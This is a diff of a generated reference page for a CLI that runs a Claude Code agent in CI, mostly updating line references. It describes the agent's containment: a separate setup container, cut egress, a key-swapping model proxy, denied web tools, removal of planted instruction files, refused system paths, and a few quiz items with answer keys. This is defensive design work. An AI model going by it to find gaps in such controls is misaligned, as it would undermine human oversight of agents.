+The workspace crosses, with the dependency folders setup left in it. The checkout does not track node_modules, so the restore's copy of the checkout leaves setup's content there.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:138-151</code>, <code>cli/src/stage/implement/sandbox.mjs:270</code></dd>
 <dd><strong>/root/.cache/ms-playwright</strong><pre>crosses: yes
-A declared path outside the refused locations crosses.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:105-127</code>, <code>cli/src/stage/implement/carry.mjs:291-294</code></dd>
+A declared path outside the refused locations crosses.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:106-128</code>, <code>cli/src/stage/implement/carry.mjs:292-295</code></dd>
 <dd><strong>/usr/local/… (npm -g, apt-get)</strong><pre>crosses: no
-Not the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:291-294</code></dd>
+Not the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:18-50</code>, <code>cli/src/stage/implement/carry.mjs:292-295</code></dd>
 <dd><strong>/root/.bashrc, /root/.claude/</strong><pre>crosses: no
 Outside the roots; and refused in a home folder even if declared.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:56-80</code>, <code>cli/src/stage/implement/carry.mjs:85-97</code></dd>
 <dd><strong>/workspace/.git/hooks/pre-commit</strong><pre>crosses: no
-The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:148</code>, <code>cli/src/stage/implement/carry.mjs:295</code>, <code>cli/src/stage.mjs:817</code></dd>
+The archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.</pre>Refs: <code>cli/src/stage/implement/carry.mjs:149</code>, <code>cli/src/stage/implement/carry.mjs:296</code>, <code>cli/src/stage.mjs:819</code></dd>
 <dd><strong>/workspace/CLAUDE.md</strong><pre>crosses: no (removed)
-CLAUDE.md is one of Claude Code's instruction files. It crosses with the workspace, then the restore removes it at any depth, with a link on its path, and copies the checkout back, whose instruction files are the trusted commit's. A trusted copy returns only where the trusted commit has one, and Agent-kit's own repository tracks no CLAUDE.md, so in this run the agent finds none.</pre>Refs: <code>cli/src/harness/claude-code.mjs:222-229</code>, <code>cli/src/stage/implement/sandbox.mjs:228-270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></dd>
+CLAUDE.md is one of Claude Code's instruction files. It crosses with the workspace, then the restore removes it at any depth, with a link on its path, and copies the checkout back, whose instruction files are the trusted commit's. A trusted copy returns only where the trusted commit has one, and Agent-kit's own repository tracks no CLAUDE.md, so in this run the agent finds none.</pre>Refs: <code>cli/src/harness/claude-code.mjs:224-231</code>, <code>cli/src/stage/implement/sandbox.mjs:228-270</code>, <code>cli/src/stage/workspace.mjs:177-187</code></dd>
 <dd><strong>a background process, an env var</strong><pre>crosses: no
-The setup container is removed with every process in it; environment variables setup exported never cross.</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:369-375</code>, <code>docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (Consequences)</code></dd>
+The setup container is removed with every process in it; environment variables setup exported never cross.</pre>Refs: <code>cli/src/deep-scan/docker-driver.mjs:480-486</code>, <code>docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (Consequences)</code></dd>
 </dl>
               <!-- records:end -->
             </div>
@@ -2441,7 +2445,7 @@ The setup container is removed with every process in it; environment variables s
    "role": "on the launch job's runner",
    "kind": "host",
    "refs": [
-    "cli/src/stage.mjs:723-731",
+    "cli/src/stage.mjs:725-733",
     "cli/src/stage/implement/sandbox.mjs:188-214",
     ".github/workflows/agent-implement-reusable.yml:832-913"
    ]
@@ -2453,7 +2457,7 @@ The setup container is removed with every process in it; environment variables s
    "kind": "container",
    "tallyHead": "Setup wrote (an example):",
    "refs": [
-    "cli/src/stage.mjs:783-807",
+    "cli/src/stage.mjs:785-809",
     "GLOSSARY.md (Setup container)"
    ]
   },
@@ -2464,8 +2468,8 @@ The setup container is removed with every process in it; environment variables s
    "kind": "container",
    "tallyHead": "Of what setup wrote:",
    "refs": [
-    "cli/src/stage.mjs:807-818",
-    "cli/src/deep-scan/docker-driver.mjs:369-378",
+    "cli/src/stage.mjs:809-820",
+    "cli/src/deep-scan/docker-driver.mjs:480-489",
     "GLOSSARY.md (Sandbox image)"
    ]
   }
@@ -2813,7 +2817,7 @@ The setup container is removed with every process in it; environment variables s
       ".github/workflows/agent-implement-reusable.yml:832-913",
       ".github/workflows/agent-implement-reusable.yml:879-888",
       "cli/src/stage.mjs:461-462",
-      "cli/src/stage.mjs:604-613"
+      "cli/src/stage.mjs:605-614"
      ],
      "detail": {
       "shape": "git checkout --detach $BASE_SHA\nagent-kit stage implement\n  --harness claude-code --model \u003cmodel> --trusted-ref $GITHUB_SHA\n  --brief implement-brief.md --input verified-plan.md\n  --result implement.json --bundle branch.bundle\n  --setup-commands setup-commands.sh\n  --setup-registries registry.npmjs.org\n  --setup-paths /root/.cache/ms-playwright\n  [--sandbox-image \u003cimage>] [--proving-run]",
@@ -2856,7 +2860,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:783-789",
+      "cli/src/stage.mjs:785-791",
       "cli/src/stage.mjs:488-514",
       "cli/src/stage/workspace.mjs:177-217",
       "cli/src/stage/review-response.mjs:115"
@@ -2880,8 +2884,8 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:790",
-      "cli/src/stage.mjs:1215-1239",
+      "cli/src/stage.mjs:792",
+      "cli/src/stage.mjs:1218-1242",
       "cli/src/stage/implement.mjs:103-120"
      ],
      "detail": {
@@ -2913,8 +2917,8 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:796-797",
-      "cli/src/deep-scan/docker-driver.mjs:381-388",
+      "cli/src/stage.mjs:798-799",
+      "cli/src/deep-scan/docker-driver.mjs:492-499",
       "cli/src/deep-scan/sbx-driver.mjs:435-443"
      ],
      "detail": {
@@ -2927,9 +2931,9 @@ The setup container is removed with every process in it; environment variables s
      "caption": "Run setup_commands under bash -eo pipefail, with CI=true; a failure ends the run.",
      "delta": [],
      "refs": [
-      "cli/src/stage.mjs:798-804",
+      "cli/src/stage.mjs:800-806",
       "cli/src/stage/implement/sandbox.mjs:155-186",
-      "cli/src/stage.mjs:873-921"
+      "cli/src/stage.mjs:875-924"
      ],
      "detail": {
       "shape": "log=$(mktemp)\nbash -eo pipefail /agent-kit/setup/setup.sh > \"$log\" 2>&1 \u003c /dev/null\ncode=$?\ntail -c 200000 \"$log\"\nexit $code\n\nenv: the egress proxy's variables + CI=true",
@@ -3009,8 +3013,8 @@ The setup container is removed with every process in it; environment variables s
      "caption": "Archive the workspace without .git/, plus each declared path setup made.",
      "delta": [],
      "refs": [
-      "cli/src/stage/implement/carry.mjs:137-150",
-      "cli/src/deep-scan/docker-driver.mjs:350-367",
+      "cli/src/stage/implement/carry.mjs:138-151",
+      "cli/src/deep-scan/docker-driver.mjs:461-478",
       "cli/src/deep-scan/sbx-driver.mjs:404-419"
      ],
      "detail": {
@@ -3052,7 +3056,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage/implement/carry.mjs:227-308",
+      "cli/src/stage/implement/carry.mjs:228-309",
       "cli/src/stage/implement/sandbox.mjs:201-206"
      ],
      "detail": {
@@ -3098,8 +3102,8 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:806",
-      "cli/src/deep-scan/sandbox-run.mjs:146-153"
+      "cli/src/stage.mjs:808",
+      "cli/src/deep-scan/sandbox-run.mjs:158-165"
      ],
      "detail": {
       "shape": "driver.cutEgress()\ndriver.egressLeft() → anything left: FAILED  the network is not cut"
@@ -3121,8 +3125,8 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:807",
-      "cli/src/deep-scan/docker-driver.mjs:369-375",
+      "cli/src/stage.mjs:809",
+      "cli/src/deep-scan/docker-driver.mjs:480-486",
       "cli/src/deep-scan/sbx-driver.mjs:421-428"
      ],
      "detail": {
@@ -3151,9 +3155,9 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/deep-scan/docker-driver.mjs:369-378",
+      "cli/src/deep-scan/docker-driver.mjs:480-489",
       "cli/src/deep-scan/sbx-driver.mjs:421-433",
-      "cli/src/stage.mjs:808-810"
+      "cli/src/stage.mjs:810-812"
      ],
      "detail": {
       "shape": "Docker:           start again from the same image, on the same network;\n                  check it is alone on its network\nDocker Sandboxes: create from the same template, by the same name;\n                  fail if any network rule is left"
@@ -3226,7 +3230,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:811",
+      "cli/src/stage.mjs:813",
       "docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (How the files cross)"
      ]
     },
@@ -3268,7 +3272,7 @@ The setup container is removed with every process in it; environment variables s
      ],
      "refs": [
       "cli/src/stage/implement/sandbox.mjs:270",
-      "cli/src/stage.mjs:812-816"
+      "cli/src/stage.mjs:814-818"
      ]
     },
     {
@@ -3285,7 +3289,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:817"
+      "cli/src/stage.mjs:819"
      ]
     }
    ]
@@ -3317,11 +3321,11 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:888-907",
-      "cli/src/deep-scan/sandbox-run.mjs:173-203",
+      "cli/src/stage.mjs:890-910",
+      "cli/src/deep-scan/sandbox-run.mjs:185-216",
       "cli/src/deep-scan/credential.mjs:54-56",
-      "cli/src/deep-scan/model-proxy.mjs:32-34",
-      "cli/src/harness/claude-code.mjs:207-208"
+      "cli/src/deep-scan/model-proxy.mjs:33-37",
+      "cli/src/harness/claude-code.mjs:209-210"
      ],
      "detail": {
       "shape": "caller key:  \u003cthe harness's placeholder>-\u003c48 random hex>, made for this run\nmodel proxy: accepts that caller key alone, sends the real key upstream,\n             forwards to the model API alone",
@@ -3347,7 +3351,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:909-921",
+      "cli/src/stage.mjs:912-924",
       "cli/src/stage/implement.mjs:21-25",
       "cli/src/stage/implement.mjs:71",
       "cli/src/stage/implement.mjs:150-189"
@@ -3374,13 +3378,13 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:927-966",
-      "cli/src/harness/claude-code.mjs:179-212",
+      "cli/src/stage.mjs:930-969",
+      "cli/src/harness/claude-code.mjs:180-214",
       "cli/src/harness/claude-code.mjs:1-2",
-      "cli/src/deep-scan/docker-driver.mjs:347-348"
+      "cli/src/deep-scan/docker-driver.mjs:458-459"
      ],
      "detail": {
-      "shape": "claude --bare --print\n  --settings '{\"env\":{\"ANTHROPIC_BASE_URL\":\"\u003cthe model proxy>\",…},\n               \"permissions\":{\"allow\":[…],\"deny\":[\"WebFetch\",\"WebSearch\"]}}'\n  --setting-sources user\n  --tools Bash,Read,Write,Edit,Glob,Grep,Agent,TodoWrite  (and --allowedTools)\n  --disallowedTools WebFetch,WebSearch\n  --permission-mode dontAsk --add-dir /agent-kit\n  --no-session-persistence [--max-turns n] [--model m] [--effort e]\nstdin: /agent-kit/in/prompt.md\nenv:   ANTHROPIC_API_KEY=\u003cthe caller key>",
+      "shape": "claude --bare --print\n  --settings '{\"env\":{\"ANTHROPIC_BASE_URL\":\"\u003cthe model proxy>\",…},\n               \"permissions\":{\"allow\":[…],\"deny\":[\"WebFetch\",\"WebSearch\"]}}'\n  --setting-sources user\n  --tools Bash,Read,Write,Edit,Glob,Grep,Agent,TodoWrite  (and --allowedTools)\n  --disallowedTools WebFetch,WebSearch\n  --permission-mode dontAsk --add-dir /agent-kit\n  --no-session-persistence [--max-turns n] --model m [--effort e]\nstdin: /agent-kit/in/prompt.md\nenv:   ANTHROPIC_API_KEY=\u003cthe caller key>",
       "note": "--bare skips CLAUDE.md and skill discovery, so the agent gets everything through its brief. On the subscription path it runs without --bare, holds the caller key as CLAUDE_CODE_OAUTH_TOKEN, may read the repository's CLAUDE.md and skills, and hooks are off. The CLI is the one pinned version in the image; nothing is installed at run time."
      }
     },
@@ -3393,9 +3397,9 @@ The setup container is removed with every process in it; environment variables s
      "caption": "Each model call goes through the proxy, which adds the real key.",
      "delta": [],
      "refs": [
-      "cli/src/stage.mjs:888-907",
-      "cli/src/deep-scan/model-proxy.mjs:32-34",
-      "cli/src/harness/claude-code.mjs:156"
+      "cli/src/stage.mjs:890-910",
+      "cli/src/deep-scan/model-proxy.mjs:33-37",
+      "cli/src/harness/claude-code.mjs:157"
      ],
      "detail": {
       "note": "Drawn once, standing for every call of the run. Nothing else leaves the container: the proxy is its only route out."
@@ -3452,8 +3456,8 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:993-999",
-      "cli/src/deep-scan/docker-driver.mjs:486-493"
+      "cli/src/stage.mjs:996-1002",
+      "cli/src/deep-scan/docker-driver.mjs:597-604"
      ]
     },
     {
@@ -3470,7 +3474,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:1064-1088",
+      "cli/src/stage.mjs:1067-1091",
       "cli/src/stage/implement.mjs:27",
       "cli/src/stage/implement.mjs:38",
       "cli/src/stage/implement.mjs:197-218"
@@ -3498,8 +3502,8 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:1089-1091",
-      "cli/src/stage.mjs:1245-1269",
+      "cli/src/stage.mjs:1092-1094",
+      "cli/src/stage.mjs:1248-1272",
       "cli/src/stage/implement.mjs:29",
       "cli/src/stage/implement.mjs:42",
       "cli/src/stage/implement.mjs:127-135"
@@ -3523,7 +3527,7 @@ The setup container is removed with every process in it; environment variables s
       }
      ],
      "refs": [
-      "cli/src/stage.mjs:1104-1118",
+      "cli/src/stage.mjs:1107-1121",
       ".github/workflows/agent-implement-reusable.yml:915-925"
      ],
      "detail": {
@@ -3568,7 +3572,7 @@ The setup container is removed with every process in it; environment variables s
     "No"
    ],
    "correct": 2,
-   "why": "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:873-921)."
+   "why": "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:875-924)."
   },
   {
    "id": "cp-global",
@@ -3592,7 +3596,7 @@ The setup container is removed with every process in it; environment variables s
     "No"
    ],
    "correct": 2,
-   "why": "The archive excludes workspace/.git, and the Launcher makes .git/ again from the checkout's commit (cli/src/stage/implement/carry.mjs:148, cli/src/stage.mjs:817)."
+   "why": "The archive excludes workspace/.git, and the Launcher makes .git/ again from the checkout's commit (cli/src/stage/implement/carry.mjs:149, cli/src/stage.mjs:819)."
   }
  ],
  "halts": [],
@@ -3646,23 +3650,23 @@ The setup container is removed with every process in it; environment variables s
    "refs": [
     ".github/workflows/agent-implement-reusable.yml:834-842",
     "cli/src/stage.mjs:473-477",
-    "cli/src/stage.mjs:888-907"
+    "cli/src/stage.mjs:890-910"
    ]
   },
   "launcher:proxy": {
    "title": "The model proxy",
    "shape": "off → on (to the model API alone) → closed before anything is copied out\naccepts only the run's caller key; sends the real key upstream",
    "refs": [
-    "cli/src/stage.mjs:888-907",
-    "cli/src/deep-scan/model-proxy.mjs:32-34",
-    "cli/src/stage.mjs:993-999"
+    "cli/src/stage.mjs:890-910",
+    "cli/src/deep-scan/model-proxy.mjs:33-37",
+    "cli/src/stage.mjs:996-1002"
    ]
   },
   "launcher:outputs": {
    "title": "The Launcher's outputs",
    "shape": "implement.json   checked: one JSON object, title and body, at most 64 KiB\nbranch.bundle    the agent's commits on the base, at most 100 MiB\nwritten on the runner; nothing filed, posted or pushed",
    "refs": [
-    "cli/src/stage.mjs:1064-1118",
+    "cli/src/stage.mjs:1067-1121",
     "cli/src/stage/implement.mjs:38",
     "cli/src/stage/implement.mjs:42"
    ]
@@ -3671,8 +3675,8 @@ The setup container is removed with every process in it; environment variables s
    "title": "What the setup container never holds",
    "shape": "the issue text, the Verified plan and the brief: copied into the agent's container only\nthe model key: in the model proxy, opened after setup is gone\na GitHub token: refused in the Launcher's environment",
    "refs": [
-    "cli/src/stage.mjs:873-921",
-    "cli/src/stage.mjs:802",
+    "cli/src/stage.mjs:875-924",
+    "cli/src/stage.mjs:804",
     "cli/src/stage.mjs:461-462"
    ]
   },
@@ -3680,7 +3684,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "/agent-kit/in",
    "shape": "brief.md          the Launcher's preamble + the launch job's brief\nprompt.md         one line, the harness's stdin\nverified-plan.md  the --input file",
    "refs": [
-    "cli/src/stage.mjs:909-921",
+    "cli/src/stage.mjs:912-924",
     "cli/src/stage/implement.mjs:21-25"
    ]
   },
@@ -3689,8 +3693,8 @@ The setup container is removed with every process in it; environment variables s
    "shape": "the one pinned version in the image; nothing installed at run time\nclaude --bare --print, prompt on stdin, settings pinned by the Launcher\nweb tools off; a placeholder caller key",
    "refs": [
     "cli/src/harness/claude-code.mjs:1-2",
-    "cli/src/harness/claude-code.mjs:179-212",
-    "cli/src/deep-scan/docker-driver.mjs:347-348"
+    "cli/src/harness/claude-code.mjs:180-214",
+    "cli/src/deep-scan/docker-driver.mjs:458-459"
    ]
   },
   "agent:out": {
@@ -3717,7 +3721,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "read from exec's output, at most 2 GiB\nchecked entry by entry on the host (see the reference: The archive check)\nany failure: FAILED  setup's files could not be carried to the agent's container",
    "refs": [
     "cli/src/stage/implement/sandbox.mjs:199-214",
-    "cli/src/stage/implement/carry.mjs:227-308"
+    "cli/src/stage/implement/carry.mjs:228-309"
    ]
   },
   "launcher:paths": {
@@ -3725,47 +3729,47 @@ The setup container is removed with every process in it; environment variables s
    "shape": "absolute paths, one per line, of letters, digits and ._@+-\nno . or .. part; trailing slashes dropped; blank lines ignored\na path that is, lies under or holds a refused location refuses the run\na path under another declared path is folded into it",
    "refs": [
     "cli/src/stage/implement/carry.mjs:10",
-    "cli/src/stage/implement/carry.mjs:105-127"
+    "cli/src/stage/implement/carry.mjs:106-128"
    ]
   },
   "setup:status": {
    "title": "Setup container",
    "shape": "a container from the Sandbox image; the first of the run\nremoved with every process in it before the agent's starts",
    "refs": [
-    "cli/src/stage.mjs:783-807",
-    "cli/src/deep-scan/docker-driver.mjs:369-375"
+    "cli/src/stage.mjs:785-809",
+    "cli/src/deep-scan/docker-driver.mjs:480-486"
    ]
   },
   "setup:egress": {
    "title": "Setup egress",
    "shape": "off → setup_registries only → cut, checked from the host\nDocker: relay to the host-side egress proxy\nDocker Sandboxes: a per-sandbox sbx policy",
    "refs": [
-    "cli/src/deep-scan/docker-driver.mjs:381-388",
+    "cli/src/deep-scan/docker-driver.mjs:492-499",
     "cli/src/deep-scan/sbx-driver.mjs:435-443",
-    "cli/src/deep-scan/sandbox-run.mjs:146-153"
+    "cli/src/deep-scan/sandbox-run.mjs:158-165"
    ]
   },
   "setup:workspace": {
    "title": "Setup's /workspace",
    "shape": "the checkout's files (instruction files the trusted commit's),\nthen what setup leaves in them\ncrosses without .git/",
    "refs": [
-    "cli/src/stage.mjs:783-789",
-    "cli/src/stage/implement/carry.mjs:137-150"
+    "cli/src/stage.mjs:785-791",
+    "cli/src/stage/implement/carry.mjs:138-151"
    ]
   },
   "setup:git": {
    "title": "Setup's .git/",
    "shape": "made from the checkout's commit before setup runs\nexcluded from the archive: never crosses",
    "refs": [
-    "cli/src/stage.mjs:790",
-    "cli/src/stage/implement/carry.mjs:148"
+    "cli/src/stage.mjs:792",
+    "cli/src/stage/implement/carry.mjs:149"
    ]
   },
   "agent:status": {
    "title": "Agent's container",
    "shape": "absent until the setup container is removed\nthen started fresh from the same image, by the same name, on the cut network",
    "refs": [
-    "cli/src/deep-scan/docker-driver.mjs:369-378",
+    "cli/src/deep-scan/docker-driver.mjs:480-489",
     "cli/src/deep-scan/sbx-driver.mjs:421-433"
    ]
   },
@@ -3773,7 +3777,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "The agent's /workspace",
    "shape": "the checked archive, unpacked\n− harness config, instruction files and links on their paths\n+ the checkout's files (instruction files the trusted commit's), copied over again\ndependency folders setup left stay",
    "refs": [
-    "cli/src/stage.mjs:811",
+    "cli/src/stage.mjs:813",
     "cli/src/stage/implement/sandbox.mjs:228-270"
    ]
   },
@@ -3781,7 +3785,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "The agent's .git/",
    "shape": "made again from the checkout's commit by the same seed script",
    "refs": [
-    "cli/src/stage.mjs:817",
+    "cli/src/stage.mjs:819",
     "cli/src/stage/implement.mjs:103-120"
    ]
   },
@@ -3789,7 +3793,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "Declared paths",
    "shape": "each declared path setup made, at the same place\none setup did not make: reported and skipped",
    "refs": [
-    "cli/src/stage/implement/carry.mjs:291-294",
+    "cli/src/stage/implement/carry.mjs:292-295",
     "cli/src/stage/implement/sandbox.mjs:207-208"
    ]
   },
@@ -3797,7 +3801,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "/workspace/node_modules/",
    "shape": "crosses: yes\nThe workspace crosses, with the dependency folders setup left in it. The checkout does not track node_modules, so the restore's copy of the checkout leaves setup's content there.",
    "refs": [
-    "cli/src/stage/implement/carry.mjs:137-150",
+    "cli/src/stage/implement/carry.mjs:138-151",
     "cli/src/stage/implement/sandbox.mjs:270"
    ]
   },
@@ -3805,8 +3809,8 @@ The setup container is removed with every process in it; environment variables s
    "title": "/root/.cache/ms-playwright",
    "shape": "crosses: yes\nA declared path outside the refused locations crosses.",
    "refs": [
-    "cli/src/stage/implement/carry.mjs:105-127",
-    "cli/src/stage/implement/carry.mjs:291-294"
+    "cli/src/stage/implement/carry.mjs:106-128",
+    "cli/src/stage/implement/carry.mjs:292-295"
    ]
   },
   "write:w3": {
@@ -3814,7 +3818,7 @@ The setup container is removed with every process in it; environment variables s
    "shape": "crosses: no\nNot the workspace and not declared; and it could not be declared, because /usr/local/bin, /usr/local/lib and /usr/bin are refused locations.",
    "refs": [
     "cli/src/stage/implement/carry.mjs:18-50",
-    "cli/src/stage/implement/carry.mjs:291-294"
+    "cli/src/stage/implement/carry.mjs:292-295"
    ]
   },
   "write:w4": {
@@ -3829,16 +3833,16 @@ The setup container is removed with every process in it; environment variables s
    "title": "/workspace/.git/hooks/pre-commit",
    "shape": "crosses: no\nThe archive excludes workspace/.git, and the check fails an entry under it; .git/ is made again from the checkout's commit.",
    "refs": [
-    "cli/src/stage/implement/carry.mjs:148",
-    "cli/src/stage/implement/carry.mjs:295",
-    "cli/src/stage.mjs:817"
+    "cli/src/stage/implement/carry.mjs:149",
+    "cli/src/stage/implement/carry.mjs:296",
+    "cli/src/stage.mjs:819"
    ]
   },
   "write:w6": {
    "title": "/workspace/CLAUDE.md",
    "shape": "crosses: no (removed)\nCLAUDE.md is one of Claude Code's instruction files. It crosses with the workspace, then the restore removes it at any depth, with a link on its path, and copies the checkout back, whose instruction files are the trusted commit's. A trusted copy returns only where the trusted commit has one, and Agent-kit's own repository tracks no CLAUDE.md, so in this run the agent finds none.",
    "refs": [
-    "cli/src/harness/claude-code.mjs:222-229",
+    "cli/src/harness/claude-code.mjs:224-231",
     "cli/src/stage/implement/sandbox.mjs:228-270",
     "cli/src/stage/workspace.mjs:177-187"
    ]
@@ -3847,7 +3851,7 @@ The setup container is removed with every process in it; environment variables s
    "title": "a background process, an env var",
    "shape": "crosses: no\nThe setup container is removed with every process in it; environment variables setup exported never cross.",
    "refs": [
-    "cli/src/deep-scan/docker-driver.mjs:369-375",
+    "cli/src/deep-scan/docker-driver.mjs:480-486",
     "docs/adr/0047-setup-runs-in-a-container-of-its-own-and-the-agent-starts-in-a-fresh-one.md (Consequences)"
    ]
   }
@@ -3873,7 +3877,7 @@ The setup container is removed with every process in it; environment variables s
     "outcome": "refused at the flag",
     "refs": [
      "cli/src/stage/implement/carry.mjs:10",
-     "cli/src/stage/implement/carry.mjs:105-116"
+     "cli/src/stage/implement/carry.mjs:106-117"
     ]
    },
    {
@@ -3882,31 +3886,31 @@ The setup container is removed with every process in it; environment variables s
     "refs": [
      "cli/src/stage/implement/carry.mjs:18-50",
      "cli/src/stage/implement/carry.mjs:56-97",
-     "cli/src/stage/implement/carry.mjs:117-122"
+     "cli/src/stage/implement/carry.mjs:118-123"
     ]
    },
    {
     "rule": "A declared path under another declared path is folded into it.",
     "outcome": "folded",
     "refs": [
-     "cli/src/stage/implement/carry.mjs:125-126"
+     "cli/src/stage/implement/carry.mjs:126-127"
     ]
    },
    {
     "rule": "A written path under /workspace crosses, unless it is under /workspace/.git. The restore then copies the checkout in again, so a file the checkout tracks gets the checkout's copy back; untracked output (dependency folders, build output) keeps setup's content.",
     "outcome": "crosses / does not cross; a tracked file: the checkout's copy",
     "refs": [
-     "cli/src/stage/implement/carry.mjs:148",
-     "cli/src/stage/implement/carry.mjs:291-295",
+     "cli/src/stage/implement/carry.mjs:149",
+     "cli/src/stage/implement/carry.mjs:292-296",
      "cli/src/stage/implement/sandbox.mjs:270",
-     "cli/src/stage.mjs:812"
+     "cli/src/stage.mjs:814"
     ]
    },
    {
     "rule": "A workspace path that is, ends with, or lies under one of Claude Code's instruction files (CLAUDE.md, CLAUDE.local.md, .claude/rules, .claude/skills, .claude/agents, .claude/commands) crosses, then is removed at any depth; the trusted commit's copy is put back only where that commit has one.",
     "outcome": "crosses, then removed (the trusted commit's copy put back where it has one)",
     "refs": [
-     "cli/src/harness/claude-code.mjs:222-229",
+     "cli/src/harness/claude-code.mjs:224-231",
      "cli/src/stage/implement/sandbox.mjs:228-241",
      "cli/src/stage/implement/sandbox.mjs:270",
      "cli/src/stage/workspace.mjs:177-187"
@@ -3916,7 +3920,7 @@ The setup container is removed with every process in it; environment variables s
     "rule": "A written path under a declared path crosses; anything else does not.",
     "outcome": "crosses / does not cross",
     "refs": [
-     "cli/src/stage/implement/carry.mjs:291-294"
+     "cli/src/stage/implement/carry.mjs:292-295"
     ]
    },
    {
@@ -3930,7 +3934,7 @@ The setup container is removed with every process in it; environment variables s
     "rule": "A workspace path that is, ends with, or lies under one of Claude Code's checkout config paths (.claude/settings.json, .claude/settings.local.json, .mcp.json, .agents/skills) crosses, then is removed at any depth; the copy of the checkout never holds it.",
     "outcome": "crosses, then removed (nothing put back)",
     "refs": [
-     "cli/src/harness/claude-code.mjs:216-221",
+     "cli/src/harness/claude-code.mjs:218-223",
      "cli/src/stage/implement/sandbox.mjs:228-241",
      "cli/src/stage/workspace.mjs:177-187"
     ]
@@ -4040,7 +4044,7 @@ The setup container is removed with every process in it; environment variables s
     "carryMaxBytes": "cli/src/stage/implement/carry.mjs:7 MAX_CARRY_BYTES",
     "setupPathsRefusedSystem": "cli/src/stage/implement/carry.mjs:18-50 REFUSED_PATHS",
     "setupPathsRefusedInHome": "cli/src/stage/implement/carry.mjs:56-80 REFUSED_IN_HOME",
-    "carryExcludes": "cli/src/stage/implement/carry.mjs:148",
+    "carryExcludes": "cli/src/stage/implement/carry.mjs:149",
     "setupShell": "cli/src/stage/implement/sandbox.mjs:170",
     "setupLogTailBytes": "cli/src/stage/implement/sandbox.mjs:20 MAX_LOG_BYTES",
     "setupPathPattern": "cli/src/stage/implement/carry.mjs:10 PATH",
@@ -4050,8 +4054,8 @@ The setup container is removed with every process in it; environment variables s
     "implementPromptPath": "cli/src/stage/implement.mjs:25 PROMPT_PATH",
     "claudeCodeWebTools": "cli/src/harness/claude-code.mjs:51 WEB_TOOLS",
     "claudeCodeTools": "cli/src/harness/claude-code.mjs:41 TOOLS",
-    "claudeCodeInstructionFiles": "cli/src/harness/claude-code.mjs:222-229 instructionFiles",
-    "claudeCodeCheckoutConfig": "cli/src/harness/claude-code.mjs:216-221 checkoutConfig"
+    "claudeCodeInstructionFiles": "cli/src/harness/claude-code.mjs:224-231 instructionFiles",
+    "claudeCodeCheckoutConfig": "cli/src/harness/claude-code.mjs:218-223 checkoutConfig"
   }
 }
     </script>
@@ -4189,75 +4193,80 @@ The setup container is removed with every process in it; environment variables s
    "start": "export function callerKeyFor(kind, harness, model) {",
    "end": "}"
   },
-  "cli/src/deep-scan/docker-driver.mjs:347-348": {
+  "cli/src/deep-scan/docker-driver.mjs:458-459": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "/** The harness is already in the image. */",
    "end": "async installAgent() {},"
   },
-  "cli/src/deep-scan/docker-driver.mjs:350-367": {
+  "cli/src/deep-scan/docker-driver.mjs:461-478": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
    "start": "/**",
    "end": "},"
   },
-  "cli/src/deep-scan/docker-driver.mjs:355-359": {
+  "cli/src/deep-scan/docker-driver.mjs:466-470": {
    "file": "cli/src/deep-scan/docker-driver.mjs",
